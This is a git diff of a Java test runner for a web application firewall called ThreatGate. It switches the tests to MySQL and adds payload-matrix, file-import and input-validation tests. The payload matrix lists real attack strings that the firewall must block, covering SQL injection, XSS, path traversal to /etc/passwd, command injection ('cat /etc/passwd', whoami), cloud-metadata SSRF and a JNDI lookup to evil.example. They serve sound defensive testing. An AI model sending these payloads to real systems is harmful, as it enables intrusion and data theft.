@@ -3,6 +3,7 @@ package com.threatgate.test;
 import com.threatgate.db.DatabaseConfig;
 import com.threatgate.db.DatabaseConnection;
 import com.threatgate.exception.AuthenticationException;
+import com.threatgate.exception.EntityNotFoundException;
 import com.threatgate.exception.InvalidDataException;
 import com.threatgate.exception.UnauthorizedRoleException;
 import com.threatgate.model.AttackLog;
@@ -29,11 +30,14 @@ import com.threatgate.service.TrafficPipelineService;
 import java.io.ByteArrayOutputStream;
 import java.io.File;
 import java.io.FileWriter;
+import java.io.IOException;
 import java.io.InputStream;
 import java.io.OutputStream;
 import java.net.HttpURLConnection;
 import java.net.URI;
 import java.nio.charset.StandardCharsets;
+import java.sql.Connection;
+import java.sql.Statement;
 import java.sql.Timestamp;
 import java.util.ArrayList;
 import java.util.List;
@@ -41,6 +45,11 @@ import java.util.Map;
 import java.util.regex.Pattern;
 
 public final class ThreatGateTestRunner {
+    private static final String MAIN_TEST_DB = "threatgate_test_main";
+    private static final String RELOAD_TEST_DB = "threatgate_test_reload";
+    private static final String TRY_TEST_DB = "threatgate_test_try";
+    private static final String DOWN_TEST_DB = "threatgate_test_down";
+
     private static int passCount = 0;
 
     private ThreatGateTestRunner() {
@@ -53,35 +62,88 @@ public final class ThreatGateTestRunner {
         String testDataDir = baseDir + File.separator + "data" + File.separator + "test_suite_run";
         deleteRecursive(new File(testDataDir));
 
-        String isolatedConfigPath = testDataDir + File.separator + "no_override.properties";
+        String baseConfigPath = baseDir + File.separator + "db.properties";
         String examplePath = baseDir + File.separator + "db.properties.example";
 
-        ThreatGateFacade facade = new ThreatGateFacade(testDataDir, isolatedConfigPath, examplePath, true, 0L);
+        ThreatGateFacade facade = openFacade(testDataDir, baseConfigPath, examplePath, MAIN_TEST_DB, true);
 
         try {
-            assertCondition(facade.isDatabaseActive() && facade.getDatabaseConfig().isEmbeddedH2(),
-                    "Test 0.1: Embedded H2 JDBC database connected and initialized automatically");
+            assertCondition(facade.isDatabaseActive()
+                            && "com.mysql.cj.jdbc.Driver".equals(facade.getDatabaseConfig().getDriver()),
+                    "Test 0.1: External MySQL JDBC database connected and schema initialized automatically");
+            assertCondition(!isClassPresent("org.h2.Driver"),
+                    "Test 0.2: Embedded H2 driver is not on the classpath (MySQL is the only database)");
 
             User[] users = runAuthAndRbacTests(facade);
             User admin = users[0];
             User viewer = users[1];
 
             runDetectionEngineTests(facade);
+            runPayloadMatrixTests(facade);
             runRulesAsDataTests(facade, admin, viewer);
             runBruteForceAndExpiryTests(facade, admin, viewer);
             runDashboardAndStreamTests(facade);
             runGenericsTests();
             runMultithreadingTests(facade);
             runFileIoTests(facade, testDataDir);
-            runJdbcAndPersistenceReloadTests(facade, admin, testDataDir, isolatedConfigPath, examplePath);
-            runTryMode500Test(testDataDir, examplePath);
+            runJdbcAndPersistenceReloadTests(facade, admin, testDataDir, baseConfigPath, examplePath);
+            runFileImportIntoDatabaseTests(facade, admin, viewer, testDataDir);
+            runInputValidationTests(facade, admin, viewer);
+            runTryMode500Test(testDataDir, baseConfigPath, examplePath);
             runWebApiBridgeTests(facade);
 
             System.out.printf("%n>>> ALL %d THREATGATE VERIFICATION ASSERTIONS PASSED SUCCESSFULLY! <<<%n", passCount);
         } finally {
             facade.shutdown();
+            dropTestDatabase(baseConfigPath, examplePath, MAIN_TEST_DB);
+            dropTestDatabase(baseConfigPath, examplePath, RELOAD_TEST_DB);
+            dropTestDatabase(baseConfigPath, examplePath, TRY_TEST_DB);
+            dropTestDatabase(baseConfigPath, examplePath, DOWN_TEST_DB);
             deleteRecursive(new File(testDataDir));
         }
+    }
+
+    private static boolean isClassPresent(String className) {
+        try {
+            Class.forName(className);
+            return true;
+        } catch (ClassNotFoundException e) {
+            return false;
+        }
+    }
+
+    private static DatabaseConfig buildTestConfig(String baseConfigPath, String examplePath, String dbName) {
+        DatabaseConfig cfg = DatabaseConfig.load(baseConfigPath, examplePath);
+        String serverUrl = cfg.getServerUrl();
+        String testUrl = serverUrl.replace("/?", "/" + dbName + "?");
+        cfg.setDatabaseName(dbName);
+        cfg.setUrl(testUrl);
+        return cfg;
+    }
+
+    private static void dropTestDatabase(String baseConfigPath, String examplePath, String dbName) {
+        DatabaseConfig cfg = buildTestConfig(baseConfigPath, examplePath, dbName);
+        DatabaseConnection connection = new DatabaseConnection(cfg);
+        try (Connection server = connection.getServerConnection();
+             Statement statement = server.createStatement()) {
+            statement.executeUpdate("DROP DATABASE IF EXISTS `" + dbName + "`");
+        } catch (Exception ignored) {
+        }
+    }
+
+    private static ThreatGateFacade openFacade(
+            String testDataDir,
+            String baseConfigPath,
+            String examplePath,
+            String dbName,
+            boolean dropFirst) throws Exception {
+        if (dropFirst) {
+            dropTestDatabase(baseConfigPath, examplePath, dbName);
+        }
+        DatabaseConfig cfg = buildTestConfig(baseConfigPath, examplePath, dbName);
+        String cfgPath = testDataDir + File.separator + dbName + ".properties";
+        cfg.saveToFile(cfgPath);
+        return new ThreatGateFacade(testDataDir, cfgPath, examplePath, 0L);
     }
 
     private static User[] runAuthAndRbacTests(ThreatGateFacade facade) throws Exception {
@@ -413,10 +475,10 @@ public final class ThreatGateTestRunner {
                 "Test 4.7: Admin unblock lifted IP block immediately");
 
         String shortIp = "203.0.113.210";
-        bruteForce.manualBlockIp(admin, shortIp, "Short TTL test", 120L);
+        bruteForce.manualBlockIp(admin, shortIp, "Short TTL test", 1200L);
         assertCondition(bruteForce.findActiveBlock(1, shortIp).isPresent(),
                 "Test 4.8a: Short TTL block active immediately");
-        Thread.sleep(160L);
+        Thread.sleep(2300L);
         assertCondition(bruteForce.findActiveBlock(1, shortIp).isEmpty(),
                 "Test 4.8b: Short TTL block expired lazily without timer");
     }
@@ -558,13 +620,14 @@ public final class ThreatGateTestRunner {
             ThreatGateFacade facade,
             User admin,
             String testDataDir,
-            String isolatedConfigPath,
+            String baseConfigPath,
             String examplePath) throws Exception {
-        DatabaseConfig dbConfig = DatabaseConfig.forEmbeddedDirectory(testDataDir, isolatedConfigPath, examplePath);
+        DatabaseConfig dbConfig = buildTestConfig(baseConfigPath, examplePath, MAIN_TEST_DB);
         DatabaseConnection dbConn = new DatabaseConnection(dbConfig);
         dbConn.loadDriver();
-        assertCondition("org.h2.Driver".equals(dbConfig.getDriver()),
-                "Test 9.1: Embedded H2 JDBC Driver loaded via Class.forName(org.h2.Driver)");
+        assertCondition("com.mysql.cj.jdbc.Driver".equals(dbConfig.getDriver())
+                        && dbConfig.getUrl().startsWith("jdbc:mysql://"),
+                "Test 9.1: MySQL JDBC Driver loaded via Class.forName(com.mysql.cj.jdbc.Driver)");
 
         List<Organization> orgs = facade.extractAllOrganizations();
         assertCondition(orgs.size() == 1 && "Demo Org".equals(orgs.get(0).getName()),
@@ -582,8 +645,7 @@ public final class ThreatGateTestRunner {
                 "Test 9.4: UserJdbcDao extracted registered users from DB");
 
         String reloadDir = testDataDir + File.separator + "reload_verify";
-        String reloadCfg = reloadDir + File.separator + "no_override.properties";
-        ThreatGateFacade firstSession = new ThreatGateFacade(reloadDir, reloadCfg, examplePath, true, 0L);
+        ThreatGateFacade firstSession = openFacade(reloadDir, baseConfigPath, examplePath, RELOAD_TEST_DB, true);
         User reloadAdmin = firstSession.getAuthService().login(
                 AuthService.DEFAULT_ADMIN_EMAIL,
                 AuthService.DEFAULT_ADMIN_PASSWORD
@@ -595,11 +657,13 @@ public final class ThreatGateTestRunner {
         firstSession.getBruteForceService().manualBlockIp(reloadAdmin, "198.51.100.250", "Persisted block", null);
         firstSession.shutdown();
 
-        ThreatGateFacade secondSession = new ThreatGateFacade(reloadDir, reloadCfg, examplePath, true, 0L);
+        ThreatGateFacade secondSession = openFacade(reloadDir, baseConfigPath, examplePath, RELOAD_TEST_DB, false);
         User persistedUser = secondSession.getAuthService().login("persisted@threatgate.dev", "Persist123!");
         List<DetectionRule> reloadedRules = secondSession.extractAllRules(1);
         List<AttackLog> reloadedLogs = secondSession.extractAllAttackLogs(1);
         List<BlockedIp> reloadedBlocks = secondSession.extractActiveBlockedIps(reloadAdmin);
+        boolean ruleCachedAfterRestart = secondSession.getRuleService().listRules(1).stream()
+                .anyMatch(rule -> rule.getPattern().contains("reload_marker"));
         secondSession.shutdown();
 
         assertCondition("persisted@threatgate.dev".equals(persistedUser.getEmail())
@@ -607,24 +671,27 @@ public final class ThreatGateTestRunner {
                         && reloadedLogs.size() == 1
                         && "203.0.113.55".equals(reloadedLogs.get(0).getIpAddress())
                         && reloadedBlocks.stream().anyMatch(b -> "198.51.100.250".equals(b.getIpAddress())),
-                "Test 9.5: Embedded H2 .mv.db persisted users, rules, attack_logs, and blocked_ips across restart");
+                "Test 9.5: MySQL persisted users, rules, attack_logs, and blocked_ips across restart");
+        assertCondition(ruleCachedAfterRestart,
+                "Test 9.6: Custom rule reloaded from MySQL into the in-memory rule cache after restart");
 
-        String csvFallbackDir = testDataDir + File.separator + "csv_fallback";
-        ThreatGateFacade offlineSession = new ThreatGateFacade(csvFallbackDir, isolatedConfigPath, examplePath, false, 0L);
-        offlineSession.getTrafficPipelineService().processSingleRequest(
-                new InspectionRequest(1, "203.0.113.88", "GET", "/home", "", "csv-fallback"));
-        offlineSession.shutdown();
-        ThreatGateFacade offlineReload = new ThreatGateFacade(csvFallbackDir, isolatedConfigPath, examplePath, false, 0L);
-        List<AttackLog> csvLogs = offlineReload.extractAllAttackLogs(1);
-        offlineReload.shutdown();
-        assertCondition(!offlineReload.isDatabaseActive() && csvLogs.size() == 1,
-                "Test 9.6: Optional offline CSV fallback mode verified independently");
+        DatabaseConfig downConfig = buildTestConfig(baseConfigPath, examplePath, DOWN_TEST_DB);
+        downConfig.setUrl("jdbc:mysql://127.0.0.1:1/" + DOWN_TEST_DB + "?useSSL=false&connectTimeout=1500");
+        downConfig.setServerUrl("jdbc:mysql://127.0.0.1:1/?useSSL=false&connectTimeout=1500");
+        String downCfgPath = testDataDir + File.separator + "down.properties";
+        downConfig.saveToFile(downCfgPath);
+        ThreatGateFacade downSession = new ThreatGateFacade(testDataDir, downCfgPath, examplePath, 0L);
+        TrafficPipelineService.WafDecision downDecision = downSession.getTrafficPipelineService().processSingleRequest(
+                new InspectionRequest(1, "203.0.113.88", "GET", "/home", "", "db-down"));
+        downSession.shutdown();
+        assertCondition(!downSession.isDatabaseActive() && downDecision.isBlocked() && downDecision.getHttpStatus() == 503,
+                "Test 9.7: MySQL unreachable -> facade reports inactive and WAF fails closed with HTTP 503");
     }
 
-    private static void runTryMode500Test(String testDataDir, String examplePath) throws Exception {
+    private static void runTryMode500Test(String testDataDir, String baseConfigPath, String examplePath)
+            throws Exception {
         String tryDir = testDataDir + File.separator + "try_mode_500";
-        String tryCfg = tryDir + File.separator + "no_override.properties";
-        ThreatGateFacade tryFacade = new ThreatGateFacade(tryDir, tryCfg, examplePath, true, 0L);
+        ThreatGateFacade tryFacade = openFacade(tryDir, baseConfigPath, examplePath, TRY_TEST_DB, true);
         try {
             User admin = tryFacade.getAuthService().login(
                     AuthService.DEFAULT_ADMIN_EMAIL,
@@ -650,7 +717,7 @@ public final class ThreatGateTestRunner {
             Map<String, Long> counts = tryFacade.getDatabaseTableCounts();
             List<BlockedIp> blocks = tryFacade.extractActiveBlockedIps(admin);
             assertCondition(counts.get("attack_logs") >= 500L && blocks.size() >= 2,
-                    "Test 10.4: Try Mode persisted >=500 attack_logs and >=2 auto-blocked IPs into H2 JDBC");
+                    "Test 10.4: Try Mode persisted >=500 attack_logs and >=2 auto-blocked IPs into MySQL");
         } finally {
             tryFacade.shutdown();
         }
@@ -698,6 +765,239 @@ public final class ThreatGateTestRunner {
         } finally {
             server.stop();
         }
+    }
+
+    private interface Action {
+        void run() throws Exception;
+    }
+
+    private static void expectThrows(Class<? extends Exception> expected, Action action, String message) {
+        try {
+            action.run();
+        } catch (Exception e) {
+            assertCondition(expected.isInstance(e), message + " (got " + e.getClass().getSimpleName() + ")");
+            return;
+        }
+        fail(message + " (no exception thrown)");
+    }
+
+    private static void runPayloadMatrixTests(ThreatGateFacade facade) {
+        DetectionEngine engine = facade.getDetectionEngine();
+        List<DetectionRule> rules = facade.getRuleService().getActiveRules(1);
+        Map<Integer, Pattern> compiled = facade.getRuleService().getCompiledPatternsSnapshot();
+
+        String[][] malicious = {
+            {"GET", "/api/users?id=1' OR '1'='1", "", "sqli-01 quote tautology"},
+            {"GET", "/api/users?id=1 OR 1=1", "", "sqli-02 numeric tautology"},
+            {"GET", "/api/users?id=1' '1'='1", "", "sqli-03 bare quoted tautology"},
+            {"GET", "/api/ 1=1", "", "sqli-04 bare 1=1 in path"},
+            {"GET", "/products?id=1 UNION SELECT username,password FROM users", "", "sqli-05 union select"},
+            {"GET", "/login?user=admin'--", "", "sqli-06 quote comment"},
+            {"GET", "/items?id=1; DROP TABLE users", "", "sqli-07 stacked query"},
+            {"GET", "/items?id=1 AND SLEEP(5)", "", "sqli-08 time based"},
+            {"GET", "/items?id=1%20UNION%20SELECT%201,2,3", "", "sqli-09 url encoded union"},
+            {"GET", "/items?id=1/*!50000UNION*//*!50000SELECT*/1,2", "", "sqli-10 mysql versioned comment"},
+            {"GET", "/items?q=%2527%2520OR%25201%253D1", "", "sqli-11 double encoded"},
+            {"POST", "/search", "q=' OR 'a'='a", "sqli-12 body tautology"},
+            {"GET", "/x?id=1 AND (SELECT 1 FROM information_schema.tables)", "", "sqli-13 information_schema"},
+            {"GET", "/search?q=<script>alert(1)</script>", "", "xss-01 script tag"},
+            {"GET", "/search?q=<img src=x onerror=alert(1)>", "", "xss-02 onerror"},
+            {"GET", "/go?u=javascript:alert(1)", "", "xss-03 javascript scheme"},
+            {"GET", "/go?u=jav%09ascript:alert(1)", "", "xss-04 tab obfuscated scheme"},
+            {"GET", "/s?q=%3Cscript%3Ealert(1)%3C/script%3E", "", "xss-05 encoded script"},
+            {"POST", "/comments", "<svg onload=alert(1)>", "xss-06 svg onload body"},
+            {"GET", "/s?q=<iframe src=//evil.example>", "", "xss-07 iframe"},
+            {"GET", "/s?q=<body onload=alert(1)>", "", "xss-08 body onload"},
+            {"GET", "/s?q=document.cookie", "", "xss-09 document.cookie"},
+            {"GET", "/files?name=../../etc/passwd", "", "lfi-01 plain traversal"},
+            {"GET", "/files?name=..%2f..%2f..%2fetc%2fpasswd", "", "lfi-02 encoded traversal"},
+            {"GET", "/files?name=%252e%252e%252f%252e%252e%252fetc/passwd", "", "lfi-03 double encoded"},
+            {"GET", "/files?name=..\\..\\windows\\win.ini", "", "lfi-04 windows traversal"},
+            {"GET", "/download?file=....//....//etc/passwd", "", "lfi-05 nested dots"},
+            {"GET", "/static/..;/..;/admin", "", "lfi-06 matrix traversal"},
+            {"GET", "/view?page=file:///etc/passwd", "", "lfi-07 file wrapper"},
+            {"GET", "/a?f=/.env", "", "lfi-08 dotfile"},
+            {"GET", "/a?f=x%00.jpg", "", "lfi-09 null byte"},
+            {"GET", "/ping?host=127.0.0.1;cat /etc/passwd", "", "rce-01 semicolon cat"},
+            {"GET", "/ping?host=8.8.8.8|whoami", "", "rce-02 pipe whoami"},
+            {"GET", "/fetch?url=http://169.254.169.254/latest/meta-data/", "", "ssrf-01 cloud metadata"},
+            {"GET", "/t?n=${jndi:ldap://evil.example/a}", "", "ssti-01 jndi"},
+            {"GET", "/h?x=%0d%0aSet-Cookie:a=b", "", "crlf-01 header injection"},
+            {"POST", "/x", "cmd=$(id)", "rce-03 command substitution body"},
+        };
+        for (String[] row : malicious) {
+            InspectionResult result = engine.inspect(
+                    new InspectionRequest(1, "10.9.9.9", row[0], row[1], row[2], "Mozilla/5.0"), rules, compiled);
+            assertCondition(result.isBlocked(), "Matrix BLOCK  [" + row[3] + "]");
+        }
+
+        InspectionResult scanner = engine.inspect(
+                new InspectionRequest(1, "10.9.9.9", "GET", "/", "", "sqlmap/1.7.2#stable"), rules, compiled);
+        assertCondition(scanner.isBlocked(), "Matrix BLOCK  [scanner-01 sqlmap user agent]");
+
+        String[][] benign = {
+            {"GET", "/search?q=hello world", "", "ok-01 plain search"},
+            {"GET", "/api/products?id=1", "", "ok-02 numeric id"},
+            {"POST", "/login", "email=a@b.com&password=Secret123", "ok-03 normal login body"},
+            {"GET", "/about", "", "ok-04 static page"},
+            {"GET", "/blog/2024/10/my-first-post", "", "ok-05 blog path"},
+            {"GET", "/search?q=O'Brien", "", "ok-06 apostrophe name"},
+            {"GET", "/search?q=please select your plan from the menu", "", "ok-07 weak select/from words"},
+            {"GET", "/api/users?name=John&age=30", "", "ok-08 two params"},
+            {"GET", "/images/logo.png", "", "ok-09 image"},
+            {"GET", "/css/site.css?v=3", "", "ok-10 css version"},
+            {"POST", "/comments", "Great article, thanks!", "ok-11 comment body"},
+            {"GET", "/search?q=2024-12-13", "", "ok-12 date"},
+            {"GET", "/api/v1/orders?status=shipped&page=2", "", "ok-13 filters"},
+            {"GET", "/products?category=books&sort=price_desc", "", "ok-14 sort"},
+            {"POST", "/contact", "name=Ann&msg=Hello, I need help with my order", "ok-15 contact form"},
+            {"GET", "/docs/getting-started", "", "ok-16 docs"},
+            {"GET", "/feed.xml", "", "ok-17 feed"},
+            {"GET", "/search?q=cat+food", "", "ok-18 plus sign"},
+            {"GET", "/user/profile?id=42", "", "ok-19 profile"},
+            {"GET", "/api/health", "", "ok-20 health"},
+            {"GET", "/robots.txt", "", "ok-21 robots"},
+            {"GET", "/search?q=javascript tutorial", "", "ok-22 word javascript"},
+            {"GET", "/search?q=drop shipping", "", "ok-23 word drop"},
+            {"GET", "/search?q=script tutorial", "", "ok-24 word script"},
+            {"GET", "/files?name=report.pdf", "", "ok-25 file name"},
+        };
+        for (String[] row : benign) {
+            InspectionResult result = engine.inspect(
+                    new InspectionRequest(1, "10.8.8.8", row[0], row[1], row[2], "Mozilla/5.0"), rules, compiled);
+            assertCondition(!result.isBlocked(), "Matrix ALLOW  [" + row[3] + "]");
+        }
+    }
+
+    private static void runFileImportIntoDatabaseTests(
+            ThreatGateFacade facade,
+            User admin,
+            User viewer,
+            String testDataDir) throws Exception {
+        FilePersistenceService fps = facade.getFilePersistenceService();
+        long rulesBefore = facade.getDatabaseTableCounts().get("rules");
+
+        String csvPath = testDataDir + File.separator + "import_rules.csv";
+        List<DetectionRule> candidate = new ArrayList<>();
+        candidate.add(new DetectionRule(0, 1, "other", "\\bcsv_import_marker\\b", 33, true,
+                "CSV import marker", new Timestamp(System.currentTimeMillis())));
+        candidate.addAll(facade.getRuleService().listRules(1).subList(0, 2));
+        fps.exportRulesToCsv(candidate, csvPath);
+        ThreatGateFacade.ImportSummary csvSummary = facade.importRulesFromCsv(admin, csvPath);
+        long rulesAfterCsv = facade.getDatabaseTableCounts().get("rules");
+        assertCondition(csvSummary.getAdded() == 1 && csvSummary.getSkipped() == 2 && rulesAfterCsv == rulesBefore + 1,
+                "Test 12.1: CSV rules imported into MySQL (1 new, 2 duplicates skipped)");
+
+        ThreatGateFacade.ImportSummary again = facade.importRulesFromCsv(admin, csvPath);
+        assertCondition(again.getAdded() == 0 && again.getSkipped() == 3,
+                "Test 12.2: Re-importing the same CSV is idempotent (no duplicate rules)");
+
+        expectThrows(UnauthorizedRoleException.class, () -> facade.importRulesFromCsv(viewer, csvPath),
+                "Test 12.3: Viewer cannot import rules from CSV");
+        expectThrows(IOException.class,
+                () -> facade.importRulesFromCsv(admin, testDataDir + File.separator + "missing_file.csv"),
+                "Test 12.4: Importing a missing CSV file raises IOException");
+
+        String tokenPath = testDataDir + File.separator + "import_tokens.txt";
+        fps.writeSampleTokenizedRulesFile(tokenPath);
+        ThreatGateFacade.ImportSummary tokenSummary = facade.importTokenizedRules(admin, tokenPath);
+        assertCondition(tokenSummary.getAdded() == 3 && tokenSummary.getSkipped() == 0,
+                "Test 12.5: StreamTokenizer rule file imported 3 new rules into MySQL");
+        ThreatGateFacade.ImportSummary tokenAgain = facade.importTokenizedRules(admin, tokenPath);
+        assertCondition(tokenAgain.getAdded() == 0 && tokenAgain.getSkipped() == 3,
+                "Test 12.6: Re-importing the token file skips all 3 duplicates");
+        expectThrows(UnauthorizedRoleException.class, () -> facade.importTokenizedRules(viewer, tokenPath),
+                "Test 12.7: Viewer cannot import tokenized rules");
+
+        String snapshotPath = testDataDir + File.separator + "cli_snapshot.bin";
+        facade.writeAuditSnapshot(admin, snapshotPath);
+        FilePersistenceService.AuditSnapshotSummary snapshot = facade.readAuditSnapshot(snapshotPath);
+        assertCondition(snapshot.getTotalRequests() > 0 && new File(snapshotPath).length() > 0,
+                "Test 12.8: Binary audit snapshot written from MySQL stats and read back");
+        expectThrows(UnauthorizedRoleException.class, () -> facade.writeAuditSnapshot(viewer, snapshotPath),
+                "Test 12.9: Viewer cannot write audit snapshots");
+
+        String backupPath = testDataDir + File.separator + "cli_snapshot_backup.bin";
+        long copied = facade.copyFile(admin, snapshotPath, backupPath);
+        assertCondition(copied == new File(snapshotPath).length() && new File(backupPath).length() == copied,
+                "Test 12.10: Byte-by-byte backup copied exact size");
+        expectThrows(IOException.class,
+                () -> facade.copyFile(admin, testDataDir + File.separator + "nope.bin", backupPath),
+                "Test 12.11: Copying a missing source file raises IOException");
+        expectThrows(UnauthorizedRoleException.class, () -> facade.copyFile(viewer, snapshotPath, backupPath),
+                "Test 12.12: Viewer cannot copy files");
+
+        facade.exportEntireDatabaseToCsv(1, admin);
+        assertCondition(new File(facade.getUsersCsvPath()).length() > 0
+                        && new File(facade.getRulesCsvPath()).length() > 0
+                        && new File(facade.getAttackLogsCsvPath()).length() > 0,
+                "Test 12.13: Entire MySQL database exported to CSV files");
+        expectThrows(UnauthorizedRoleException.class, () -> facade.exportEntireDatabaseToCsv(1, viewer),
+                "Test 12.14: Viewer cannot export the database");
+    }
+
+    private static void runInputValidationTests(ThreatGateFacade facade, User admin, User viewer) throws Exception {
+        AuthService auth = facade.getAuthService();
+        RuleService rules = facade.getRuleService();
+
+        expectThrows(AuthenticationException.class, () -> auth.login("", "x"), "Test 13.1: Blank email rejected");
+        expectThrows(AuthenticationException.class, () -> auth.login("a@b.com", null), "Test 13.2: Null password rejected");
+        expectThrows(AuthenticationException.class,
+                () -> auth.login("admin@threatgate.dev' OR '1'='1", "x"),
+                "Test 13.3: SQL injection in login email neutralised by PreparedStatement");
+        expectThrows(InvalidDataException.class, () -> auth.register("not-an-email", "Password123", 1),
+                "Test 13.4: Invalid email rejected on register");
+        expectThrows(InvalidDataException.class, () -> auth.register("short@threatgate.dev", "short", 1),
+                "Test 13.5: Short password rejected on register");
+        expectThrows(InvalidDataException.class, () -> auth.register("org@threatgate.dev", "Password123", 0),
+                "Test 13.6: Non-positive organization id rejected");
+        expectThrows(InvalidDataException.class, () -> rules.addRule(admin, "sqli", "abc", 0, "w0"),
+                "Test 13.7: Rule weight 0 rejected");
+        expectThrows(InvalidDataException.class, () -> rules.addRule(admin, "sqli", "abc", 101, "w101"),
+                "Test 13.8: Rule weight 101 rejected");
+        expectThrows(InvalidDataException.class, () -> rules.addRule(admin, "sqli", "([unclosed", 50, "bad regex"),
+                "Test 13.9: Invalid regex rejected");
+        expectThrows(InvalidDataException.class, () -> rules.addRule(admin, "bogus", "abc", 50, "bad category"),
+                "Test 13.10: Unknown category rejected");
+        expectThrows(InvalidDataException.class, () -> rules.addRule(admin, "sqli", "  ", 50, "blank pattern"),
+                "Test 13.11: Blank pattern rejected");
+        expectThrows(UnauthorizedRoleException.class, () -> rules.addRule(viewer, "sqli", "abc", 50, "viewer"),
+                "Test 13.12: Viewer cannot add rules");
+        expectThrows(UnauthorizedRoleException.class,
+                () -> facade.getBruteForceService().manualBlockIp(viewer, "1.2.3.4", "x", null),
+                "Test 13.13: Viewer cannot block IPs");
+        expectThrows(InvalidDataException.class,
+                () -> facade.getBruteForceService().manualBlockIp(admin, "  ", "x", null),
+                "Test 13.14: Blank IP rejected on manual block");
+        expectThrows(EntityNotFoundException.class,
+                () -> facade.getBruteForceService().unblockIp(admin, 999999),
+                "Test 13.15: Unblocking an unknown record id raises EntityNotFoundException");
+        expectThrows(EntityNotFoundException.class, () -> rules.updateRule(admin, 999999, true, null),
+                "Test 13.16: Updating an unknown rule raises EntityNotFoundException");
+        expectThrows(EntityNotFoundException.class, () -> rules.deleteRule(admin, 999999),
+                "Test 13.17: Deleting an unknown rule raises EntityNotFoundException");
+        expectThrows(UnauthorizedRoleException.class, () -> facade.extractAllUsers(viewer),
+                "Test 13.18: Viewer cannot extract the users table");
+        expectThrows(UnauthorizedRoleException.class, () -> auth.requireRole(null, "admin"),
+                "Test 13.19: Null actor rejected by role check");
+
+        List<AttackLog> clampedPage = facade.getAttackLogService().getPagedLogs(1, -5, 1000, "all", "all");
+        assertCondition(clampedPage.size() <= 100, "Test 13.20: Page size clamped to 100 and negative page to 1");
+        List<AttackLog> clampedRecent = facade.getAttackLogService().listRecentLogs(1, 0);
+        assertCondition(clampedRecent.size() <= 1, "Test 13.21: Recent-log limit clamped to at least 1");
+
+        DetectionEngine engine = facade.getDetectionEngine();
+        List<DetectionRule> active = rules.getActiveRules(1);
+        Map<Integer, Pattern> compiled = rules.getCompiledPatternsSnapshot();
+        InspectionResult emptyUrl = engine.inspect(new InspectionRequest(1, "1.1.1.1", "GET", "", "", ""), active, compiled);
+        assertCondition(!emptyUrl.isBlocked(), "Test 13.22: Empty URL handled without error");
+        InspectionResult nullParts = engine.inspect(new InspectionRequest(1, "1.1.1.1", "GET", "/x", null, null), active, compiled);
+        assertCondition(!nullParts.isBlocked(), "Test 13.23: Null body and user-agent handled without error");
+        String padding = "a".repeat(30_000);
+        InspectionResult tailAttack = engine.inspect(
+                new InspectionRequest(1, "1.1.1.1", "POST", "/upload", padding + "<script>alert(1)</script>", "Mozilla/5.0"),
+                active, compiled);
+        assertCondition(tailAttack.isBlocked(), "Test 13.24: Attack hidden after 30 KB of padding still detected");
     }
 
     private static HttpResponse sendHttp(String url, String method, String body, String token) throws Exception {
